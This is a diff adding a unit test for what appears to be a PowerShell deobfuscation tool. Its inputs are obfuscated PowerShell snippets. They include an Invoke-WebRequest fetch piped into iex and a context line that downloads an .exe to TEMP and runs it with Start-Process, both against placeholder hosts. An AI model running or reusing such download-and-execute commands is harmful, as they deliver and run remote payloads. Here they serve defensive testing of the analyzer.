@@ -132,6 +132,19 @@ test('PowerShell: a variable the script has not set yet is $null; one it never s
   assert.ok(!u || !u.layers.length, 'an unknown variable makes the code unknown');
 });
 
+test('PowerShell: what a cmdlet or a method may have set is not known', () => {
+  for (const src of [
+    "$r = 'a'; Invoke-WebRequest 'http://x.example.invalid' -OutVariable r | Out-Null; iex $r",
+    "$x = 0; $null = [int]::TryParse('5', [ref]$x); iex ('v' + $x)",
+    "$h = @{ a = 'i'; b = 'e'; c = 'x' }; iex (-join $h.Values)",
+    "if ((Get-Random) -gt 5) { function f { 'iex' } }; iex (f)",
+    ". .\\lib.ps1; iex ('v' + $later); $later = 1",
+  ]) {
+    const c = ps(src);
+    assert.ok(!c || !c.layers.length, src + ' → ' + (c && JSON.stringify(c.layers)));
+  }
+});
+
 test('PowerShell: what cannot be known stays as the script wrote it', () => {
   const c = ps("$p = \"$env:TEMP\\\" + ('a' + '.exe')\nInvoke-WebRequest -Uri ('ht' + 'tps://cdn.example.invalid/a.exe') -OutFile $p\nStart-Process $p");
   assert.match(c.deobfuscated, /\$p = "\$env:TEMP\\" \+ 'a\.exe'/);
